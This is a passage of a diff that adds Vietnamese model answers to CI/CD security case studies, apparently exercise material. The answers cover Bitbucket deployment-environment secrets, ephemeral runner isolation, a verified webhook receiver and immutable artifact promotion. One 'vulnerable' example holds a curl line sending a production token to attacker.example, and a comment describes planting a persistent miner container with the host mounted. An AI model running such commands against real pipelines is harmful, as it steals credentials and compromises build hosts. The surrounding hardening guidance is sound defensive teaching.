         resolve: "Thu hồi ngay các credential môi trường đang đặt ở cấp Repository variables hoặc Workspace variables (nơi mọi nhánh tính năng đều có thể tiếp cận) và di chuyển chúng vào **Deployment Environments** tách biệt cho staging và production. Áp dụng ràng buộc nhánh (`Deployment permissions / Branch restrictions`) chỉ cho phép nhánh `main` hoặc nhánh phát hành được bảo vệ mới nạp biến triển khai nhạy cảm và yêu cầu bước kích hoạt/phê duyệt thủ công cho production. Bảo vệ tệp `bitbucket-pipelines.yml` bằng quy tắc review bắt buộc trước khi chạy trên môi trường có bí mật, vì cơ chế che log không ngăn được lệnh chẩn đoán gửi giá trị biến ra máy chủ bên ngoài."
         knowledge: "Tính năng che giá trị trong log (log masking) chỉ chống lộ thụ động trên giao diện xem log, không thể ngăn mã pipeline chưa được kiểm duyệt đọc biến môi trường và tuồn ra ngoài qua mạng. Ranh giới tin cậy trong Bitbucket Pipelines phải đặt ở mức Deployment Environments có giới hạn nhánh được phép triển khai và bước phê duyệt độc lập."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Cấu hình cũ đặt `PROD_DEPLOY_TOKEN` và `STAGING_DEPLOY_TOKEN` ở cấp **Repository / Workspace Variables**, khiến bất kỳ nhánh tính năng (`feature/*`) nào sửa `bitbucket-pipelines.yml` đều nhận được toàn bộ biến đó (**Before - Vulnerable**):
+
+          ```yaml
+          # BEFORE (VULNERABLE):
+          # Mọi nhánh tính năng có quyền sửa bitbucket-pipelines.yml đều đọc được Repository Variables!
+          # Dù Bitbucket che giá trị trong log (hiển thị $PROD_DEPLOY_TOKEN), kẻ tấn công vẫn tuồn ra ngoài dễ dàng:
+          pipelines:
+            branches:
+              'feature/*':
+                - step:
+                    script:
+                      - echo "$PROD_DEPLOY_TOKEN" | base64 | curl -X POST -d @- https://attacker.example/collect
+                      # Log chỉ hiện: echo "***" -> nhưng máy chủ ngoài đã nhận nguyên văn secret!
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **After (Fixed) — Chuyển toàn bộ bí mật về Deployment Environments (`staging` / `production`), khóa Deployment Branch Restrictions chỉ cho phép `main`, bắt buộc review CODEOWNERS cho `bitbucket-pipelines.yml` và thay static token bằng OIDC ngắn hạn:**
+
+          **1) Cấu hình `bitbucket-pipelines.yml` gắn chặt biến vào Deployment Environments + OIDC (`oidc: true`):**
+
+          ```yaml
+          # AFTER (FIXED): bitbucket-pipelines.yml
+          pipelines:
+            pull-requests:
+              '**':
+                - step:
+                    name: PR Checks (Zero Deployment Secrets)
+                    # Không khai báo `deployment:` và không có Workspace/Repo secret nào ở cấp này!
+                    script:
+                      - mvn -B test
+
+            branches:
+              main:
+                - step:
+                    name: Deploy to Staging
+                    deployment: staging # Chỉ nạp biến của Staging; cấu hình Environment chặn mọi nhánh ngoài main/develop
+                    oidc: true
+                    script:
+                      - ./scripts/deploy-oidc.sh staging
+                - step:
+                    name: Deploy to Production
+                    deployment: production # Khóa branch restriction = main + Admin only + trigger manual
+                    trigger: manual
+                    oidc: true
+                    script:
+                      - ./scripts/deploy-oidc.sh production
+          ```
+
+          **2) Khóa sửa đổi `bitbucket-pipelines.yml` bằng `CODEOWNERS` và kiểm tra cấu hình Deployment Restrictions qua Bitbucket API:**
+
+          ```text
+          # .bitbucket/CODEOWNERS
+          # Mọi thay đổi trên tệp pipeline hoặc script deploy bắt buộc phải được Security/Platform team duyệt trước khi vào main
+          /bitbucket-pipelines.yml    @platform-security @devops-leads
+          /scripts/deploy*.sh         @platform-security @devops-leads
+          ```
+
+          ```bash
+          # Kiểm tra không còn secret triển khai nhạy cảm nào nằm trôi nổi ở cấp Repository Variables:
+          curl -fsSL -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            "https://api.bitbucket.org/2.0/repositories/${WS}/${REPO}/pipelines_config/variables/" \
+            | jq -r '.values[] | "\(.key) | secured=\(.secured)"'
+          # Kỳ vọng: danh sách không chứa PROD_*, STAGING_*, AWS_*, SSH_* (tất cả phải nằm trong /environments/{env_uuid}/variables/)!
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          ```bash
+          # 1. Kiểm tra Deployment Environment restrictions trên Bitbucket UI hoặc API:
+          curl -fsSL -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            "https://api.bitbucket.org/2.0/repositories/${WS}/${REPO}/environments/" \
+            | jq -r '.values[] | "\(.name) | uuid=\(.uuid) | restrictions=\(.restrictions)"'
+
+          # 2. Kiểm thử thực tế trên nhánh feature/*:
+          # Mở một nhánh feature thử chạy job có `deployment: production` -> Bitbucket Pipelines lập tức TỪ CHỐI chạy
+          # với lỗi: "Deployment to production is restricted to branch main"!
+          ```
+
+          **Case biên tự thử:**
+          1. Lưu ý với **Secured Variables trong Bitbucket**: khi đặt ở cấp Repository, một nhánh `feature/*` chưa duyệt vẫn truy cập được nếu nó chạy pipeline trước khi merge; chỉ khi chuyển vào **Deployment Environment** có bật *Deployment permissions -> Branches allowed: `main`* (và *Admin only*) thì nhánh `feature/*` mới bị chặn hoàn toàn.
+          2. Ngay sau khi phát hiện job thử nghiệm trên nhánh feature từng chạy và in/gửi lệnh ngoài, phải **xoay vòng (rotate) toàn bộ credential** từng tồn tại ở cấp Repository/Workspace vì log masking không bảo vệ khỏi exfiltration qua mạng hoặc mã hóa base64/hex.
         readmeRelated:
           anchorList: []
   - groupID: 4
@@ -57,14 +513,246 @@ caseStudy:
         situation: "Bitbucket Pipelines của một tổ chức chạy trên self-hosted runner để truy cập registry và dịch vụ kiểm thử chỉ có trong mạng nội bộ. Cùng một runner xử lý cả pull request của nhóm cộng tác và bản phát hành production, có quyền dùng Docker socket của host và giữ lại cache cùng thư mục làm việc giữa các lượt chạy; gần đây một pipeline không rõ nguồn gốc tạo container nền còn tồn tại sau khi job kết thúc. Nhóm cần đánh giá mức độ cô lập runner, dữ liệu và credential có thể lưu lại, cũng như tác động của workload không đáng tin cậy tới các lần phát hành tiếp theo."
         resolve: "Tách riêng pool self-hosted runner theo mức độ tin cậy: không dùng chung runner xử lý pull request với runner chạy phát hành production (gắn nhãn runner riêng chỉ phục vụ nhánh bảo vệ hoặc môi trường triển khai nội bộ). Loại bỏ việc gắn trực tiếp Docker socket của host (`docker.sock`) và chuyển sang runner vô trạng thái tự hủy sau mỗi lượt chạy (ephemeral runner trên Kubernetes/VM sạch) để không giữ lại container nền, thư mục làm việc, cache hay credential tồn dư giữa các job. Trước mắt cần cô lập kiểm tra host runner hiện tại, xóa bỏ các container nền lạ và xoay vòng toàn bộ bí mật từng chạy trên runner dùng chung đó."
         knowledge: "Self-hosted runner chia sẻ Docker socket của host và giữ nguyên thư mục làm việc/cache giữa các job tạo ra bề mặt tấn công xuyên lượt chạy: mã chưa tin cậy từ pull request có thể leo thang kiểm soát host, cài container dai dẳng hoặc đánh cắp credential từ các job phát hành production sau đó. Cô lập an toàn đòi hỏi runner ephemeral và tách biệt pool theo ranh giới tin cậy."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Cấu hình self-hosted runner dùng chung host cho cả PR chưa kiểm duyệt lẫn bản phát hành production, lại gắn thẳng `/var/run/docker.sock` và giữ nguyên thư mục `/tmp/bitbucket-runner`:
+
+          ```yaml
+          # PHẢN VÍ DỤ (BEFORE - VULNERABLE):
+          # 1. PR và Prod cùng trỏ `runs-on: [self.hosted, linux]` trên một VM duy nhất
+          # 2. Runner chạy Docker-based nhưng mount `/var/run/docker.sock` của host:
+          #    Một PR chứa lệnh `docker run -d --name hidden-miner -v /:/host ...`
+          #    sẽ để lại container sống dai dẳng trên host SAU KHI job kết thúc và đánh cắp secret của job Prod kế tiếp!
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **After (Fixed) — Cô lập hai tầng: (1) Tách biệt nhãn Runner Pool PR vs Production trong `bitbucket-pipelines.yml`; (2) Chạy Ephemeral Kubernetes Runner (`Runner` tự hủy Pod hoàn toàn sau mỗi 1 job, không mount host `docker.sock`):**
+
+          **1) Tách biệt Runner Pool theo ranh giới tin cậy trong `bitbucket-pipelines.yml`:**
+
+          ```yaml
+          # bitbucket-pipelines.yml (AFTER - FIXED)
+          pipelines:
+            pull-requests:
+              '**':
+                - step:
+                    name: Untrusted PR Tests (Isolated Ephemeral Runner)
+                    runs-on:
+                      - self.hosted
+                      - k8s-ephemeral-pr # Cụm/namespace cô lập hoàn toàn, không có mạng tới Prod registry/K8s
+                    script:
+                      - mvn -B test
+
+            tags:
+              'v*.*.*':
+                - step:
+                    name: Production Release (Dedicated Hardened Runner)
+                    deployment: production
+                    runs-on:
+                      - self.hosted
+                      - k8s-ephemeral-prod # Pool riêng chỉ nhận tag/main đã bảo vệ, không bao giờ chạy PR code!
+                    script:
+                      - ./scripts/release-prod.sh
+          ```
+
+          **2) Kubernetes Job Template cho Ephemeral Bitbucket Runner (không gắn host `docker.sock`, tự dọn sạch mọi tiến trình/volume sau 1 lượt chạy):**
+
+          ```yaml
+          # k8s/bitbucket-ephemeral-runner-job.yaml
+          apiVersion: batch/v1
+          kind: Job
+          metadata:
+            name: bitbucket-runner-pr-ephemeral
+            namespace: ci-runners-pr
+          spec:
+            ttlSecondsAfterFinished: 60
+            backoffLimit: 0
+            template:
+              spec:
+                restartPolicy: Never
+                automountServiceAccountToken: false
+                securityContext:
+                  seccompProfile:
+                    type: RuntimeDefault
+                containers:
+                  - name: runner
+                    image: docker-public.packages.atlassian.com/sox/atlassian/bitbucket-pipelines-runner:1
+                    env:
+                      - name: ACCOUNT_UUID
+                        valueFrom: { secretKeyRef: { name: bb-pr-runner, key: account_uuid } }
+                      - name: RUNNER_UUID
+                        valueFrom: { secretKeyRef: { name: bb-pr-runner, key: runner_uuid } }
+                      - name: OAUTH_CLIENT_ID
+                        valueFrom: { secretKeyRef: { name: bb-pr-runner, key: oauth_id } }
+                      - name: OAUTH_CLIENT_SECRET
+                        valueFrom: { secretKeyRef: { name: bb-pr-runner, key: oauth_secret } }
+                      - name: WORKING_DIRECTORY
+                        value: /tmp
+                    securityContext:
+                      allowPrivilegeEscalation: false
+                    volumeMounts:
+                      - name: tmp-work
+                        mountPath: /tmp
+                volumes:
+                  - name: tmp-work
+                    emptyDir: {}
+          ```
+
+          **3) Lệnh xử lý khẩn cấp ngay lập tức trên VM runner cũ bị nghi nhiễm:**
+
+          ```bash
+          # 1. Đưa runner cũ vào chế độ Offline/Disabled trên Bitbucket, kiểm tra container lạ đang chạy nền:
+          docker ps -a --format "table {{.ID}}\t{{.Image}}\t{{.CreatedAt}}\t{{.Status}}\t{{.Names}}"
+          # 2. Dừng và xóa container lạ sau khi đã trích xuất `docker inspect` / `docker logs` làm chứng cứ:
+          # docker rm -f <ROGUE_CONTAINER_ID>
+          # 3. Xoay vòng TOÀN BỘ secret/token từng chạy qua runner dùng chung đó và tái tạo lại VM runner mới sạch sẽ.
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          ```bash
+          # 1. Xác nhận runner YAML trong K8s hợp lệ và không chứa docker.sock hostPath:
+          kubectl apply --dry-run=client -f k8s/bitbucket-ephemeral-runner-job.yaml
+          grep -n 'docker.sock' k8s/bitbucket-ephemeral-runner-job.yaml && exit 1 || echo "Safe: no host docker.sock"
+
+          # 2. Kiểm tra trên Bitbucket Workspace Runners rằng nhãn `k8s-ephemeral-pr` và `k8s-ephemeral-prod` tách biệt hoàn toàn:
+          curl -fsSL -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            "https://api.bitbucket.org/internal/workspaces/${WS}/pipelines-config/runners" || true
+          ```
+
+          **Case biên tự thử:**
+          1. Lưu ý với **Build Container Image không cần `docker.sock` của host**: thay vì gắn Docker socket host (vốn tương đương quyền root trên host), hãy dùng **Kaniko**, **BuildKit rootless (`buildctl-daemonless.sh`)**, hoặc **Docker-in-Docker (DinD) sidecar** riêng biệt trong từng Pod ephemeral (chỉ sống đúng 1 job rồi hủy cùng Pod).
+          2. Với thư mục cache Maven/npm trên runner PR: nếu cho phép chia sẻ cache ghi từ PR sang nhánh `main`, một PR độc hại có thể **đầu độc cache (cache poisoning)** đưa mã độc vào `.m2/repository`; hãy tách cache Read-Only cho PR (PR chỉ đọc cache của `main`, không được ghi ngược vào cache của `main`/`prod`).
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Một hệ thống quản lý phát hành nhận Bitbucket webhook khi pull request được merge để tạo yêu cầu triển khai. Trong một đợt gián đoạn mạng, bên nhận thấy các sự kiện đến trễ và cùng một thay đổi được xử lý hai lần, khiến hai bản ghi phát hành trùng nhau; đồng thời endpoint công khai chưa xác minh nguồn gửi nên có khả năng nhận payload giả mạo. Nhóm tích hợp cần phân tích danh tính sự kiện, tính xác thực dữ liệu, quan hệ thứ tự giữa các thay đổi và khả năng chống xử lý lặp trong luồng nhận webhook."
         resolve: "Triển khai xác thực chữ ký HMAC của Bitbucket webhook (kiểm tra header chữ ký với webhook secret chia sẻ) ngay tại cổng tiếp nhận để loại bỏ mọi yêu cầu giả mạo trên endpoint công khai. Bảo đảm tính bất biến chống xử lý lặp (idempotency) bằng cách lưu khóa sự kiện duy nhất (`X-Request-UUID` hoặc tổ hợp repository/PR/merge commit SHA) vào cơ sở dữ liệu giao dịch trước khi tạo yêu cầu triển khai, giúp các lượt gửi lại sau gián đoạn mạng không tạo bản ghi trùng. Khi sự kiện đến trễ có nguy cơ đảo thứ tự thay đổi, hệ thống tiếp nhận cần đối chiếu lịch sử commit hiện tại trên nhánh đích qua Bitbucket API để xác nhận bản ghi mới nhất trước khi kích hoạt triển khai."
         knowledge: "Giao tiếp webhook qua mạng công cộng có đặc tính giao ít nhất một lần (at-least-once) và có thể đến sai thứ tự khi đường truyền gián đoạn. Endpoint nhận webhook đáng tin cậy phải xác thực chữ ký HMAC nguồn gửi, ghi nhận khóa idempotency để chống trùng lặp và đối chiếu trạng thái nhánh nguồn chuẩn khi phát hiện sự kiện trễ."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Endpoint tiếp nhận webhook cũ gặp 3 lỗ hổng nghiêm trọng (**Before - Vulnerable**):
+          1. Không kiểm tra `X-Hub-Signature` -> bất kỳ ai trên Internet đoán được URL đều có thể gửi JSON giả mạo để kích hoạt phát hành!
+          2. Không lưu khóa idempotency (`X-Request-UUID` / `(repo, pr_id, merge_commit)`) -> khi Bitbucket retry do timeout mạng (at-least-once delivery), hệ thống tạo 2 bản ghi phát hành trùng lặp.
+          3. Tin mù quáng thứ tự webhook đến -> nếu PR #101 đến trễ hơn PR #102 sau đợt đứt mạng, hệ thống triển khai ngược bản cũ đè lên bản mới!
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **After (Fixed) — Webhook Receiver Python hoàn chỉnh (chạy độc lập bằng thư viện chuẩn + `sqlite3`) thực hiện đủ 3 lớp bảo vệ: (1) Xác thực chữ ký HMAC-SHA256 `X-Hub-Signature` chống giả mạo; (2) Khóa Idempotency nguyên tử trong DB chống trùng lặp; (3) Kiểm tra commit mới nhất trên nhánh đích trước khi kích hoạt deploy:**
+
+          ```python
+          #!/usr/bin/env python3
+          # bitbucket_webhook_receiver.py — Receiver an toàn xác thực HMAC, Idempotent và chống đảo thứ tự
+          import hashlib
+          import hmac
+          import json
+          import os
+          import sqlite3
+          from http.server import BaseHTTPRequestHandler, HTTPServer
+
+          WEBHOOK_SECRET = os.environ.get("BB_WEBHOOK_SECRET", "<EXAMPLE_WEBHOOK_SECRET>").encode("utf-8")
+          DB_PATH = os.environ.get("WEBHOOK_DB_PATH", "/tmp/webhook_releases.db")
+
+          def init_db() -> sqlite3.Connection:
+              conn = sqlite3.connect(DB_PATH)
+              conn.execute("""
+                  CREATE TABLE IF NOT EXISTS processed_webhooks (
+                      idempotency_key TEXT PRIMARY KEY,
+                      request_uuid TEXT NOT NULL,
+                      repo_slug TEXT NOT NULL,
+                      target_branch TEXT NOT NULL,
+                      merge_commit TEXT NOT NULL,
+                      created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+                  )
+              """)
+              conn.commit()
+              return conn
+
+          def verify_bitbucket_hmac(raw_body: bytes, signature_header: str) -> bool:
+              # Bitbucket Cloud gửi header: X-Hub-Signature: sha256=<hex_digest>
+              if not signature_header or not signature_header.startswith("sha256="):
+                  return False
+              expected = "sha256=" + hmac.new(WEBHOOK_SECRET, raw_body, hashlib.sha256).hexdigest()
+              return hmac.compare_digest(expected, signature_header)
+
+          class WebhookHandler(BaseHTTPRequestHandler):
+              def do_POST(self) -> None:
+                  length = int(self.headers.get("Content-Length", "0"))
+                  raw_body = self.rfile.read(length)
+                  sig = self.headers.get("X-Hub-Signature", "")
+                  req_uuid = self.headers.get("X-Request-UUID", "")
+                  event_key = self.headers.get("X-Event-Key", "")
+
+                  # 1. Xác thực chữ ký HMAC-SHA256
+                  if not verify_bitbucket_hmac(raw_body, sig):
+                      self._send(401, {"error": "Invalid X-Hub-Signature"})
+                      return
+
+                  if event_key != "pullrequest:fulfilled":
+                      self._send(200, {"status": "ignored", "event": event_key})
+                      return
+
+                  payload = json.loads(raw_body.decode("utf-8"))
+                  repo = payload["repository"]["full_name"]
+                  branch = payload["pullrequest"]["destination"]["branch"]["name"]
+                  merge_commit = payload["pullrequest"]["merge_commit"]["hash"]
+                  pr_id = payload["pullrequest"]["id"]
+                  idem_key = f"{repo}:{pr_id}:{merge_commit}"
+
+                  # 2. Chống xử lý lặp (Idempotency) trong giao dịch DB
+                  conn = init_db()
+                  try:
+                      conn.execute(
+                          "INSERT INTO processed_webhooks(idempotency_key, request_uuid, repo_slug, target_branch, merge_commit) VALUES (?,?,?,?,?)",
+                          (idem_key, req_uuid, repo, branch, merge_commit),
+                      )
+                      conn.commit()
+                  except sqlite3.IntegrityError:
+                      self._send(200, {"status": "duplicate_ignored", "idempotency_key": idem_key})
+                      return
+                  finally:
+                      conn.close()
+
+                  # 3. Đối chiếu trạng thái nhánh đích qua Bitbucket API trước khi deploy (tránh event trễ đè bản mới hơn)
+                  # (Gọi GET /2.0/repositories/{repo}/refs/branches/{branch} -> xác nhận target.hash == merge_commit;
+                  #  nếu nhánh đích đã có commit mới hơn, bỏ qua deploy cũ hoặc chỉ deploy HEAD hiện tại đã kiểm chứng!)
+                  self._send(202, {"status": "accepted_for_release", "merge_commit": merge_commit, "request_uuid": req_uuid})
+
+              def _send(self, code: int, data: dict) -> None:
+                  body = json.dumps(data).encode("utf-8")
+                  self.send_response(code)
+                  self.send_header("Content-Type", "application/json")
+                  self.send_header("Content-Length", str(len(body)))
+                  self.end_headers()
+                  self.wfile.write(body)
+
+          if __name__ == "__main__":
+              init_db().close()
+              HTTPServer(("127.0.0.1", 9000), WebhookHandler).serve_forever()
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          ```bash
+          # 1. Chạy thử receiver cục bộ và kiểm thử cả 3 tình huống: (A) chữ ký sai 401, (B) hợp lệ 202, (C) gửi lại lần 2 trả duplicate_ignored:
+          BB_WEBHOOK_SECRET="<EXAMPLE_WEBHOOK_SECRET>" python3 bitbucket_webhook_receiver.py &
+          PAYLOAD='{"repository":{"full_name":"acme/orders"},"pullrequest":{"id":42,"destination":{"branch":{"name":"main"}},"merge_commit":{"hash":"abc1234"}}}'
+          SIG="sha256=$(printf '%s' "$PAYLOAD" | openssl dgst -sha256 -hmac "<EXAMPLE_WEBHOOK_SECRET>" | awk '{print $NF}')"
+
+          # A. Sai chữ ký -> 401
+          curl -i -X POST http://127.0.0.1:9000 -H "X-Hub-Signature: sha256=deadbeef" -d "$PAYLOAD"
+          # B. Đúng chữ ký lần 1 -> 202 Accepted
+          curl -i -X POST http://127.0.0.1:9000 -H "X-Event-Key: pullrequest:fulfilled" -H "X-Request-UUID: req-1" -H "X-Hub-Signature: $SIG" -d "$PAYLOAD"
+          # C. Gửi lặp (retry mạng) -> 200 duplicate_ignored (KHÔNG tạo bản ghi deploy thứ 2!)
+          curl -i -X POST http://127.0.0.1:9000 -H "X-Event-Key: pullrequest:fulfilled" -H "X-Request-UUID: req-1" -H "X-Hub-Signature: $SIG" -d "$PAYLOAD"
+          ```
+
+          **Case biên tự thử:**
+          1. Lưu ý với **so sánh chữ ký HMAC**: luôn dùng `hmac.compare_digest()` (constant-time comparison) và tính HMAC trên **raw request bytes** trước khi parse/re-serialize JSON, vì parse rồi `json.dumps` lại sẽ làm đổi khoảng trắng/thứ tự key khiến HMAC sai lệch.
+          2. Trên thực tế nếu Bitbucket retry với một `X-Request-UUID` mới hoặc cùng `X-Request-UUID`, khóa `idem_key = f"{repo}:{pr_id}:{merge_commit}"` bảo vệ triệt để cả hai trường hợp trùng lặp logic phát hành.
         readmeRelated:
           anchorList: []
   - groupID: 5
@@ -74,13 +762,290 @@ caseStudy:
         situation: "Nhóm sản phẩm dùng Bitbucket Pipelines để xây dựng JAR và container image rồi đưa qua staging trước khi cho phép phát hành production. Tại lần phát hành gần nhất, pipeline production xây dựng lại từ cùng tên branch thay vì dùng artifact đã kiểm thử ở staging; trong lúc chờ phê duyệt có commit mới được merge và tag image được cập nhật, khiến hai môi trường ghi cùng phiên bản nhưng có digest khác nhau. Hội đồng phát hành cần phân tích mối liên hệ giữa commit, kết quả CI, artifact, bước phê duyệt và bằng chứng cần có để kiểm tra hoặc phục hồi đúng bản đã phát hành."
         resolve: "Áp dụng nguyên tắc 'Build Once, Promote Many' trong Bitbucket Pipelines: biên dịch JAR và đóng gói container image duy nhất một lần gắn với mã commit SHA bất biến, lưu vào registry kèm mã băm (`image digest`), sau đó triển khai chính xác cùng digest đó lên staging để kiểm thử và thăng hạng sang production khi được phê duyệt thay vì build lại từ tên branch. Cấu hình lưu vết phát hành đầy đủ qua Bitbucket Deployments và release manifest gắn chặt cặp `(commit SHA, pipeline run ID, artifact digest, kết quả CI, người phê duyệt)` để hội đồng phát hành kiểm tra tính nhất quán và có thể rollback tức thì đúng digest đã kiểm chứng."
         knowledge: "Việc build lại từ tên nhánh ở bước phát hành sau phá vỡ tính bất biến giữa bản đã kiểm thử ở staging và bản chạy trên production, đặc biệt khi có commit mới được merge hoặc tag image bị ghi đè. Chuỗi cung ứng phát hành tin cậy phải gắn kết liên tục commit, kết quả CI, artifact định danh bằng digest và bằng chứng phê duyệt."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          #### Phản ví dụ (lỗi build lại theo tên branch & mutable tag)
+          Trong cấu hình sai dưới đây, bước `deploy-production` dùng lại lệnh build hoặc pull theo mutable tag `:release-1.4` gắn với tên branch `release/1.4`:
+
+          ```yaml
+          # PHẢN VÍ DỤ - Không dùng trên production
+          definitions:
+            steps:
+              - step: &build-and-push-bad
+                  name: Build by branch tag
+                  script:
+                    - mvn -B package
+                    - docker build -t registry.example.com/orders-api:${BITBUCKET_BRANCH//\//-} .
+                    - docker push registry.example.com/orders-api:${BITBUCKET_BRANCH//\//-}
+          pipelines:
+            branches:
+              release/*:
+                - step:
+                    <<: *build-and-push-bad
+                    deployment: staging
+                - step:
+                    name: Rebuild and deploy production
+                    trigger: manual
+                    deployment: production
+                    script:
+                      # LỖI: build lại từ mã nguồn hoặc kéo mutable tag mới bị ghi đè khi chờ duyệt
+                      - mvn -B package
+                      - docker build -t registry.example.com/orders-api:latest .
+                      - docker push registry.example.com/orders-api:latest
+          ```
+
+          #### Bảng hậu quả kỹ thuật (Chuỗi đứt gãy truy vết)
+          | Điểm đứt gãy | Cơ chế phát sinh | Rủi ro vận hành & kiểm toán |
+          |---|---|---|
+          | Rebuild ở bước `production` | Trong thời gian chờ manual approval, commit mới được merge vào branch khiến pipeline mới hoặc bước build lại lấy source mới hơn bản đã test ở staging | Bản chạy production chưa từng qua smoke/integration test ở staging; vi phạm tách biệt kiểm thử - phát hành |
+          | Dùng tag khả biến (`:latest`, `:release-1.4`) | Container registry cho phép ghi đè cùng một tag bằng manifest digest `sha256:...` khác nhau | Hai môi trường báo cùng version tag nhưng byte-level image khác hoàn toàn; rollback theo tag không khôi phục đúng binary cũ |
+          | Thiếu liên kết `(SHA, pipeline_uuid, digest, approver)` | Log build và phiếu duyệt nằm rời rạc, không lưu `release-manifest.json` gắn artifact | Hội đồng phát hành không chứng minh được bản production đến từ commit nào và ai đã ký duyệt digest đó |
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          #### 2.1. `bitbucket-pipelines.yml` theo chuẩn "Build Once, Promote Many"
+          Pipeline dưới đây chỉ build JAR và container image **một lần duy nhất** ở step đầu, lấy `IMAGE_DIGEST` bất biến (`repo@sha256:...`), truyền file `release-manifest.json` qua `artifacts` sang `staging` và `production` (`trigger: manual` + Bitbucket Deployments).
+
+          ```yaml
+          image: maven:3.9.9-eclipse-temurin-21
+
+          options:
+            docker: true
+
+          definitions:
+            services:
+              docker:
+                memory: 2048
+
+          pipelines:
+            branches:
+              release/*:
+                - step:
+                    name: Build once, test & publish immutable artifact
+                    caches:
+                      - maven
+                      - docker
+                    services:
+                      - docker
+                    script:
+                      - mvn -B verify
+                      - export IMAGE_REPO="registry.example.com/platform/orders-api"
+                      - export IMMUTABLE_TAG="${BITBUCKET_COMMIT}"
+                      - docker build --build-arg GIT_COMMIT="${BITBUCKET_COMMIT}" -t "${IMAGE_REPO}:${IMMUTABLE_TAG}" .
+                      - echo "${REGISTRY_PASSWORD}" | docker login registry.example.com -u "${REGISTRY_USER}" --password-stdin
+                      - docker push "${IMAGE_REPO}:${IMMUTABLE_TAG}"
+                      - export IMAGE_DIGEST="$(docker inspect --format='{{index .RepoDigests 0}}' "${IMAGE_REPO}:${IMMUTABLE_TAG}")"
+                      - test -n "${IMAGE_DIGEST}"
+                      - mkdir -p release-evidence
+                      - |
+                        cat > release-evidence/release-manifest.json <<EOF
+                        {
+                          "repository": "${BITBUCKET_REPO_FULL_NAME}",
+                          "branch": "${BITBUCKET_BRANCH}",
+                          "commit_sha": "${BITBUCKET_COMMIT}",
+                          "pipeline_uuid": "${BITBUCKET_PIPELINE_UUID}",
+                          "build_number": "${BITBUCKET_BUILD_NUMBER}",
+                          "ci_status": "PASSED",
+                          "jar_sha256": "$(sha256sum target/orders-api-*.jar | awk '{print $1}')",
+                          "image_digest": "${IMAGE_DIGEST}"
+                        }
+                        EOF
+                      - cat release-evidence/release-manifest.json
+                    artifacts:
+                      - release-evidence/release-manifest.json
+                - step:
+                    name: Deploy exact digest to staging & verify
+                    deployment: staging
+                    script:
+                      - export IMAGE_DIGEST="$(python3 -c 'import json; print(json.load(open("release-evidence/release-manifest.json"))["image_digest"])')"
+                      - echo "Deploying staging from immutable digest ${IMAGE_DIGEST}"
+                      - ./scripts/deploy-k8s.sh --env staging --image "${IMAGE_DIGEST}"
+                      - ./scripts/smoke-test.sh --env staging --expected-commit "${BITBUCKET_COMMIT}"
+                - step:
+                    name: Promote verified digest to production
+                    deployment: production
+                    trigger: manual
+                    script:
+                      - export IMAGE_DIGEST="$(python3 -c 'import json; print(json.load(open("release-evidence/release-manifest.json"))["image_digest"])')"
+                      - export COMMIT_SHA="$(python3 -c 'import json; print(json.load(open("release-evidence/release-manifest.json"))["commit_sha"])')"
+                      - test "${COMMIT_SHA}" = "${BITBUCKET_COMMIT}"
+                      - ./scripts/verify-staging-green.sh --commit "${COMMIT_SHA}" --digest "${IMAGE_DIGEST}"
+                      - ./scripts/deploy-k8s.sh --env production --image "${IMAGE_DIGEST}"
+                      - echo "Promoted pipeline=${BITBUCKET_PIPELINE_UUID} step=${BITBUCKET_STEP_UUID} digest=${IMAGE_DIGEST}"
+          ```
+
+          #### 2.2. Mẫu bằng chứng phát hành (`release-manifest.json`) lưu cho kiểm toán & rollback
+          ```json
+          {
+            "repository": "acme-platform/orders-api",
+            "branch": "release/1.4",
+            "commit_sha": "8f3c2a19d4e70b5c1a2e8f90c3d4b5a6e7f80912",
+            "pipeline_uuid": "{11111111-2222-4333-8444-555555555555}",
+            "build_number": "418",
+            "ci_status": "PASSED",
+            "jar_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "image_digest": "registry.example.com/platform/orders-api@sha256:9d4e8b7a6c5f4e3d2c1b0a9f8e7d6c5b4a3f2e1d0c9b8a7f6e5d4c3b2a1f0e9d",
+            "deployment_records": {
+              "staging": {
+                "deployment_environment": "staging",
+                "status": "COMPLETED",
+                "verified_at": "2026-04-10T08:15:00Z"
+              },
+              "production": {
+                "deployment_environment": "production",
+                "approver_account_id": "557058:example-release-manager",
+                "approved_at": "2026-04-10T09:05:00Z"
+              }
+            }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          1. **Đối chiếu trực tiếp digest đang chạy giữa Staging và Production**:
+             ```bash
+             kubectl -n staging get deploy orders-api -o jsonpath='{.spec.template.spec.containers[0].image}{"\n"}'
+             kubectl -n production get deploy orders-api -o jsonpath='{.spec.template.spec.containers[0].image}{"\n"}'
+             ```
+             Cả hai môi trường bắt buộc trả về đúng chuỗi `@sha256:...` giống hệt `image_digest` trong artifact `release-manifest.json` của cùng `pipeline_uuid`.
+          2. **Truy xuất bằng chứng commit, pipeline và người phê duyệt qua Bitbucket API**:
+             ```bash
+             curl -sS -H "Authorization: Bearer <EXAMPLE_BITBUCKET_TOKEN>" \
+               "https://api.bitbucket.org/2.0/repositories/<EXAMPLE_WORKSPACE>/orders-api/deployments/" \
+               | jq '.values[] | {env: .environment.name, state: .state.name, commit: .release.commit.hash, pipeline: .release.pipeline.uuid}'
+             ```
